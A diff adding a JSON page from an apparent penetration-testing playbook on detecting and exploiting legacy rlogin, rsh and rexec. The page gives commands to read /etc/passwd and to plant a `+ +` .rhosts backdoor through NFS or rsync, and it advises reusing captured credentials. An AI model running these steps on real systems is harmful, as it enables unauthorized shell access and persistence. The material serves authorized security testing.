@@ -1,0 +1,389 @@
+{
+ "slug": "r-services",
+ "title": "r-services — rlogin, rsh & rexec",
+ "navTitle": "",
+ "icon": "🖧",
+ "sector": "network",
+ "group": "network",
+ "groupLabel": "Network Services",
+ "kind": "service",
+ "order": 170,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "rservices"
+ ],
+ "description": "the Berkeley r-services (`rexec` 512, `rlogin` 513, `rsh` 514) authenticate with host trust instead of passwords. If a home directory trusts your address — or the wildcard `+ +` — you get a shell with no credential at all. They are rare on modern networks and common in legacy labs, so the whole page is about proving trust and then writing it.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "r-services-detect-r-services",
+   "title": "Detect r-services",
+   "rawTitle": "Detect r-services",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "r-services-01",
+     "n": "01",
+     "title": "Probe the three ports",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo nmap -sV -p512,513,514 <TARGET_IP>\nnmap -p512,513,514 --script banner <TARGET_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`512/tcp rexec`, `513/tcp login`, `514/tcp shell`, or an `rsh`/`rlogin` banner.",
+      "decision": "any of the three answers → Step 02. Only 514/udp responds → that is syslog, not rsh; ignore it.",
+      "next": "Step 02.",
+      "mistake": "scanning 514/udp and reporting \"rsh open\". rsh is TCP 514; UDP 514 is syslog and is unrelated.",
+      "evidence": "the port states and the service banners."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-anonymous-access",
+   "title": "Anonymous access",
+   "rawTitle": "Anonymous access",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "r-services-02",
+     "n": "02",
+     "title": "Read the banner",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nc -nv <TARGET_IP> 513\nnc -nv <TARGET_IP> 512"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a login prompt on 513 or an error that still proves the daemon is listening.",
+      "decision": "the daemon answers → Step 03. Connection refused → the service is filtered or disabled.",
+      "next": "Step 03.",
+      "mistake": "expecting a version banner like SSH. r-services often send nothing until you type, so the TCP connect itself is the signal.",
+      "evidence": "the port, the prompt, and the daemon response."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "r-services-03",
+     "n": "03",
+     "title": "Test host trust with rlogin",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "rlogin <TARGET_IP> -l <USERNAME>\nrlogin <TARGET_IP> -l root\nid"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`rlogin` is not installed on the audit host (`sudo apt install rsh-client`).",
+      "lookFor": "a shell prompt without a password prompt.",
+      "decision": "a shell opens → Step 05. `Permission denied` → your host is not trusted; try `rsh` in Step 04 and then the write path in Step 05.",
+      "next": "Step 04 or Step 05.",
+      "mistake": "assuming a password prompt means the service is patched. rlogin falls back to a password; host trust is a separate check.",
+      "evidence": "the login command, the prompt, and `id`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "r-services-04",
+     "n": "04",
+     "title": "Try rsh and rexec",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "rsh <TARGET_IP> -l <USERNAME> id\nrsh <TARGET_IP> -l <USERNAME> \"cat /etc/passwd\"\nrexec <TARGET_IP> -l <USERNAME> -p '<PASSWORD>' id\nrcp <FILE> <USERNAME>@<TARGET_IP>:/tmp/<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`rsh` and `rexec` are not installed on the audit host (`sudo apt install rsh-client`).",
+      "lookFor": "command output without a password, or a rexec prompt that accepts the credential.",
+      "decision": "command execution works → Step 05. Trust denied → Step 06. rexec accepts a password → reuse it elsewhere.",
+      "next": "Step 05 or Step 06.",
+      "mistake": "quoting the remote command incorrectly. `rsh` passes the rest of the line to the remote shell; quote anything with spaces or pipes.",
+      "evidence": "the command, its output, and the account it ran as."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-enumerate",
+   "title": "Enumerate",
+   "rawTitle": "Enumerate",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "r-services-05",
+     "n": "05",
+     "title": "List logged-in users",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "rusers -al <TARGET_IP>\nrwho"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`rusers` and `rwho` are not installed on the audit host (`sudo apt install rwho`).",
+      "lookFor": "usernames, terminal lines, login times, and idle time.",
+      "decision": "a real username appears → go back to Step 03 with that name. `rwho` returns nothing → it is broadcast-based; it only works on the local segment, not across a router.",
+      "next": "Step 03.",
+      "mistake": "running `rwho` across a pivot. It relies on broadcast and will not cross a routed boundary.",
+      "evidence": "the user list with login times."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-exploit",
+   "title": "Exploit",
+   "rawTitle": "Exploit",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "r-services-06",
+     "n": "06",
+     "title": "Write a trust file",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "mount -t nfs <TARGET_IP>:/home /mnt/nfs -o nolock\nls -la /mnt/nfs/<USERNAME>\necho \"+ +\" > /mnt/nfs/<USERNAME>/.rhosts\nchmod 644 /mnt/nfs/<USERNAME>/.rhosts\nrlogin <TARGET_IP> -l <USERNAME>"
+      },
+      {
+       "lang": "bash",
+       "code": "rsync -av .rhosts rsync://<TARGET_IP>/<SHARE_NAME>/home/<USERNAME>/.rhosts"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "a writable path to a home directory — an exported NFS share, a writable rsync module, or an existing shell as another user. This changes target state; confirm scope first.",
+      "lookFor": "`.rhosts` written with `+ +` and a passwordless `rlogin` afterwards.",
+      "decision": "login works → capture proof, then remove the file. Write denied → the home is read-only; harvest its contents instead.",
+      "next": "evidence capture and cleanup.",
+      "mistake": "leaving `+ +` behind. It grants every host on the network passwordless access to that account; remove it as soon as proof is captured.",
+      "evidence": "the write command, the file content, the login, and the cleanup."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "rservices",
+     "tags": [
+      "rservices"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "512–514/tcp open",
+       "Read the banner (Step 02)",
+       "Confuse 514/udp with rsh"
+      ],
+      [
+       "`rlogin` gives a shell",
+       "Enumerate as that user (Step 05)",
+       "Stop at `id`"
+      ],
+      [
+       "Trust denied",
+       "Try `rsh`/`rexec` (Step 04)",
+       "Assume the service is dead"
+      ],
+      [
+       "A home is writable",
+       "Write `.rhosts` (Step 06)",
+       "Leave `+ +` behind"
+      ],
+      [
+       "`rusers` lists a user",
+       "Retry `rlogin` as that name",
+       "Run `rwho` across a router"
+      ],
+      [
+       "rexec accepts a password",
+       "Reuse the credential",
+       "Ignore it as legacy"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`Permission denied`",
+       "Host not in `.rhosts`",
+       "Use `rsh`, then the write path"
+      ],
+      [
+       "`Connection refused`",
+       "Daemon disabled",
+       "Confirm from the pivot"
+      ],
+      [
+       "`rlogin: command not found`",
+       "Client not installed",
+       "`sudo apt install rsh-client`"
+      ],
+      [
+       "`rwho` returns nothing",
+       "Broadcast does not cross routers",
+       "Run on the local segment"
+      ],
+      [
+       "Login loops or hangs",
+       "Reverse DNS or PAM issue",
+       "Try the numeric IP and `-l`"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The open ports and their banners.",
+      "The trust test and the account it authenticated.",
+      "The `.rhosts` content and where it was written.",
+      "The `id` output from the remote shell.",
+      "The cleanup that removed the trust file."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`man rlogin`, `man rsh`, `man rexec`.",
+      "MIT Kerberos r-services history:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "r-services-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes. `rlogin`, `rsh`, `rexec`, `rwho` and `rusers` are not installed on the audit host, so every step that uses them is **Documented** and environment dependent. No target was contacted. Step 06 is **Advanced**, state-changing, and must be reversed."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 6,
+ "commandCount": 7
+}
